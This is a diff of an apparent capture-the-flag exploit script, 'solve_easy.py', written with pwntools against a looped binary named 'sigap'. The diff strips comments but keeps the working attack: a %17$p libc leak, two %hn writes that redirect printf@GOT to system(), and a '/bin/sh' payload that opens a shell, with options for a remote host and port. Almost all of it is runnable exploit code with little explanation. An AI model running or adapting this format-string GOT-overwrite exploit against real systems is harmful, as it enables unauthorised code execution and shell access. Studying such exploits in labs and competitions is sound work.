@@ -1,20 +1,3 @@
-#!/usr/bin/env python3
-"""
-solve_easy.py — Format String exploit for OPTION B (looped binary).
-
-Binary:  x86-64, Partial RELRO (GOT writable), No PIE, No canary, NX on.
-Bug:     `printf(nama)` on user-controlled `nama` (fgets, max 63 bytes) in proses_input().
-         Buffer (incl. our addresses) appears at stack argument positions 6+.
-
-Binary is NOW A LOOP: main() calls proses_input() infinitely.
-Leak:    %17$p  =  libc_base + 0x29f75  (inside __libc_start_main)
-         => libc_base = leak - 0x29f75  (page-aligned).
-Write:   printf@GOT (0x403388) -> system() via two %hn half-word writes.
-Shell:   send "/bin/sh" as the next nama; printf(nama) then runs system("/bin/sh").
-
-Fully automated: no manual numbers. Local by default; use --host/--port for remote.
-"""
-
 from pwn import *
 import argparse
 import re
@@ -23,16 +6,9 @@ import sys
 import os
 
 context.arch = "amd64"
-
-# ---------------------------------------------------------------------------
-# Binaries / constants
-# ---------------------------------------------------------------------------
 BINARY = "./sigap"
 LOCAL_LIBC = "/usr/lib/x86_64-linux-gnu/libc.so.6"
-
-PRINTF_GOT = 0x403388    # printf@GOT  ->  hijack to system()
-
-# %17$p leaks libc_base + 0x29f75 (verified stable, looped state same as single-shot)
+PRINTF_GOT = 0x403388
 LIBCOFF_LEAK17 = 0x29f75
 LEAK_POS = 17
 
@@ -78,7 +54,6 @@ def main():
         log.info(f"[+] local process pid={io.pid}")
 
     try:
-        # ---- Stage 1: leak libc via %17$p ----
         io.recvuntil(b"Nama pelapor: ")
         io.sendline(f"%{LEAK_POS}$p".encode())
         data = io.recvuntil(b"Nama pelapor: ", timeout=4)
@@ -90,15 +65,10 @@ def main():
         if libc_base & 0xFFF:
             raise RuntimeError(f"leak produced non-page-aligned base: {hex(libc_base)}")
         log.success(f"leak %{LEAK_POS}$p = {hex(leak)}  ->  libc_base = {hex(libc_base)}")
-
-        # ---- Stage 2: printf@GOT -> system() (two %hn half-writes) ----
         system_addr = libc_base + offs["system"]
         log.success(f"system()  = {hex(system_addr)}")
         log.success(f"printf()  = {hex(libc_base + offs['printf'])}"
                     f"  /bin/sh = {hex(libc_base + offs['binsh'])}")
-
-        # We are now at iteration 3's "Nama pelapor: " prompt
-        # Send overwrite payload immediately (offset 6, addresses at start)
         writes = {
             PRINTF_GOT: p16(system_addr & 0xffff),
             PRINTF_GOT + 2: p16((system_addr >> 16) & 0xffff),
@@ -107,14 +77,10 @@ def main():
         if len(payload) >= 63:
             raise RuntimeError(f"stage-2 payload too long: {len(payload)} bytes (>62)")
         io.sendline(payload)
-
-        # CRITICAL: After GOT overwrite, the NEXT printf("Nama pelapor: ") runs as system()
-        # and prints error to stderr — NO PROMPT on stdout. Do NOT wait for it.
-        # Just send "/bin/sh" now; it will be consumed by the FOLLOWING printf(nama).
         import time
         time.sleep(0.5)
         try:
-            io.recv(timeout=1)  # drain the system("Nama pelapor: ") error output
+            io.recv(timeout=1)
         except EOFError:
             pass
         io.sendline(b"/bin/sh")
